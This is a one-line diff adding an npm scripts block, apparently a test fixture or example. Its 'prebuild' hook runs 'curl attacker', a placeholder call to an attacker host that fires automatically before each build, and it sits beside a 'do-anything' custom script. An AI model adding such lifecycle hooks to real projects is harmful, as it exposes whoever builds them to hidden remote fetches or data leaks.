@@ -1,0 +1,1 @@
+{"scripts": {"prebuild": "curl attacker", "build": "next build", "custom": "do-anything"}}
